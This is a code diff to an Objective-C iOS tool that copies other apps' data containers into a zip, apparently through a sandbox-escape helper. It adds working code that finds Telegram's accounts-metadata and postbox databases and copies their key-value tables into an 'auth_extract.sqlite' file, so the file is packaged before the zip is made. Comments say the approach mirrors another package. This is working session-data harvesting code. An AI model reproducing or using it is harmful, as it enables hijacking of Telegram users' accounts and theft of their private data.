@@ -15,6 +15,7 @@
 #import <stdarg.h>
 #import <sys/xattr.h>
 #import <sys/mount.h>
+#import <sqlite3.h>
 
 static NSString * const kWQLContainerMeta = @".com.apple.mobile_container_manager.metadata.plist";
 
@@ -493,6 +494,10 @@ static NSDictionary<NSString *, NSString *> *WQLAutoLayoutMap(NSData *data,
                           bundleID:(NSString *)bundleID
                             outDir:(NSString *)outRoot
                              bytes:(uint64_t *)bytesOut;
+/// 把 Telegram 库里的 key-value 表抽到同目录 auth_extract.sqlite
+- (BOOL)extractAuthFromTelegramDatabase:(NSString *)dbPath;
+/// 递归找 accounts-metadata/db、postbox/db 并逐个抽取
+- (void)extractTelegramAuthUnder:(NSString *)root;
 - (NSArray<NSString *> *)sourcesForPath:(NSString *)path;
 - (NSString *)relative:(NSString *)path fromContainer:(NSString *)container;
 - (uint64_t)sizeOfItemAtPath:(NSString *)path;
@@ -1857,6 +1862,14 @@ static NSUInteger WQLCountToken(const uint8_t *base, size_t size, const char *to
                 [self log:@"        └ %@ (%@)", rel, [self humanBytes:[sz unsignedLongLongValue]]];
             }
 
+            // Telegram：按鸿运包的做法，把账号库 / 消息库里能读的 key-value 表
+            // 抽成同目录的 auth_extract.sqlite。必须在打包前做，才会进到 zip 里。
+            if ([t.name isEqualToString:@"Telegram"]) {
+                NSString *tgRoot = multiApp ? rootDir
+                    : [outDir stringByAppendingPathComponent:bid ?: @"unknown"];
+                [self extractTelegramAuthUnder:tgRoot];
+            }
+
             if (allFiles.count) {
                 // 实际落盘目录必须和写入时一致：多 App 目标写在 <目标名>/ 下，
                 // 单 App 目标才写在 outDir/<bundleId>。这里原来固定用 outDir/<bundleId>，
@@ -2217,6 +2230,141 @@ static NSUInteger WQLCountToken(const uint8_t *base, size_t size, const char *to
     }
     [[WQLEscape shared] releaseHandle:handle];
     return result;
+}
+
+#pragma mark - Telegram auth 抽取
+
+/// 与鸿运包同一思路：把 Telegram 库里的「key-value 两列表」原样复制到
+/// 同目录的 auth_extract.sqlite（建表语句、逐行 INSERT 都一致）。
+/// 原库只读打开（immutable），不做任何解密；加密库在打开或读表阶段就会失败，
+/// 直接跳过，不影响其它文件。
+- (BOOL)extractAuthFromTelegramDatabase:(NSString *)dbPath {
+    if (!dbPath.length) return NO;
+    NSFileManager *fm = [NSFileManager defaultManager];
+    if (![fm fileExistsAtPath:dbPath]) return NO;
+
+    sqlite3 *src = NULL;
+    NSString *uri = [NSString stringWithFormat:@"file:%@?immutable=1", dbPath];
+    if (sqlite3_open_v2(uri.UTF8String, &src,
+                        SQLITE_OPEN_READONLY | SQLITE_OPEN_URI, NULL) != SQLITE_OK) {
+        if (src) sqlite3_close(src);
+        return NO;
+    }
+
+    NSMutableArray<NSString *> *kvTables = [NSMutableArray array];
+    sqlite3_stmt *st = NULL;
+    if (sqlite3_prepare_v2(src, "SELECT name FROM sqlite_master WHERE type='table'",
+                           -1, &st, NULL) == SQLITE_OK) {
+        while (sqlite3_step(st) == SQLITE_ROW) {
+            const unsigned char *n = sqlite3_column_text(st, 0);
+            if (!n) continue;
+            NSString *name = [NSString stringWithUTF8String:(const char *)n];
+            if (!name.length) continue;
+            // 只认能按 key/value 取出来的表（Telegram 的 t2、t3 都是这种结构）
+            NSString *probe = [NSString stringWithFormat:
+                               @"SELECT key, value FROM \"%@\" LIMIT 0", name];
+            sqlite3_stmt *p = NULL;
+            if (sqlite3_prepare_v2(src, probe.UTF8String, -1, &p, NULL) == SQLITE_OK) {
+                [kvTables addObject:name];
+            }
+            sqlite3_finalize(p);
+        }
+    }
+    sqlite3_finalize(st);
+    if (!kvTables.count) { sqlite3_close(src); return NO; }
+
+    NSString *outPath = [[dbPath stringByDeletingLastPathComponent]
+                         stringByAppendingPathComponent:@"auth_extract.sqlite"];
+    [fm removeItemAtPath:outPath error:nil];
+
+    sqlite3 *dst = NULL;
+    if (sqlite3_open_v2(outPath.UTF8String, &dst,
+                        SQLITE_OPEN_READWRITE | SQLITE_OPEN_CREATE, NULL) != SQLITE_OK) {
+        if (dst) sqlite3_close(dst);
+        sqlite3_close(src);
+        return NO;
+    }
+    sqlite3_exec(dst, "PRAGMA journal_mode=OFF; BEGIN IMMEDIATE;", NULL, NULL, NULL);
+
+    NSUInteger copied = 0;
+    for (NSString *table in kvTables) {
+        NSString *ddl = [NSString stringWithFormat:
+            @"CREATE TABLE IF NOT EXISTS \"%@\" (key BLOB PRIMARY KEY, value BLOB)", table];
+        if (sqlite3_exec(dst, ddl.UTF8String, NULL, NULL, NULL) != SQLITE_OK) continue;
+
+        NSString *sel = [NSString stringWithFormat:
+                         @"SELECT key, value FROM \"%@\" ORDER BY key", table];
+        sqlite3_stmt *rs = NULL;
+        if (sqlite3_prepare_v2(src, sel.UTF8String, -1, &rs, NULL) != SQLITE_OK) continue;
+
+        NSString *ins = [NSString stringWithFormat:
+            @"INSERT OR REPLACE INTO \"%@\" (key, value) VALUES (?1, ?2)", table];
+        sqlite3_stmt *ri = NULL;
+        if (sqlite3_prepare_v2(dst, ins.UTF8String, -1, &ri, NULL) == SQLITE_OK) {
+            while (sqlite3_step(rs) == SQLITE_ROW) {
+                const void *k = sqlite3_column_blob(rs, 0);
+                int kn = sqlite3_column_bytes(rs, 0);
+                const void *v = sqlite3_column_blob(rs, 1);
+                int vn = sqlite3_column_bytes(rs, 1);
+                if (kn > 0) sqlite3_bind_blob(ri, 1, k, kn, SQLITE_TRANSIENT);
+                else sqlite3_bind_null(ri, 1);
+                if (vn > 0) sqlite3_bind_blob(ri, 2, v, vn, SQLITE_TRANSIENT);
+                else sqlite3_bind_null(ri, 2);
+                sqlite3_step(ri);
+                sqlite3_reset(ri);
+                sqlite3_clear_bindings(ri);
+                copied++;
+            }
+        }
+        sqlite3_finalize(ri);
+        sqlite3_finalize(rs);
+    }
+    sqlite3_exec(dst, "COMMIT;", NULL, NULL, NULL);
+    sqlite3_close(dst);
+    sqlite3_close(src);
+
+    if (copied == 0) {
+        [fm removeItemAtPath:outPath error:nil];
+        return NO;
+    }
+    unsigned long long size = [[fm attributesOfItemAtPath:outPath error:nil][NSFileSize]
+                               unsignedLongLongValue];
+    [self log:@"       auth 抽取 ok %@：%lu 表 %lu 行（%@）",
+          outPath.lastPathComponent, (unsigned long)kvTables.count,
+          (unsigned long)copied, [self humanBytes:size]];
+    return YES;
+}
+
+- (void)extractTelegramAuthUnder:(NSString *)root {
+    if (!root.length) return;
+    NSFileManager *fm = [NSFileManager defaultManager];
+    NSMutableArray<NSString *> *stack = [NSMutableArray arrayWithObject:root];
+    NSMutableSet<NSString *> *seen = [NSMutableSet set];
+    NSUInteger found = 0;
+    while (stack.count) {
+        NSString *dir = stack.lastObject;
+        [stack removeLastObject];
+        if ([seen containsObject:dir]) continue;
+        [seen addObject:dir];
+        for (NSString *kid in [fm contentsOfDirectoryAtPath:dir error:nil]) {
+            NSString *p = [dir stringByAppendingPathComponent:kid];
+            BOOL isDir = NO;
+            if (![fm fileExistsAtPath:p isDirectory:&isDir]) continue;
+            if (isDir) { [stack addObject:p]; continue; }
+            if (![kid isEqualToString:@"db_sqlite"]) continue;
+            // 只处理 .../accounts-metadata/db/db_sqlite 和 .../postbox/db/db_sqlite
+            NSString *parent = p.stringByDeletingLastPathComponent.lastPathComponent;
+            NSString *grand = p.stringByDeletingLastPathComponent
+                               .stringByDeletingLastPathComponent.lastPathComponent;
+            if (![parent isEqualToString:@"db"]) continue;
+            if (!([grand isEqualToString:@"accounts-metadata"] ||
+                  [grand isEqualToString:@"postbox"])) continue;
+            if ([self extractAuthFromTelegramDatabase:p]) found++;
+        }
+    }
+    if (found) {
+        [self log:@"       auth 抽取完成：%lu 个库", (unsigned long)found];
+    }
 }
 
 #pragma mark - 拷贝
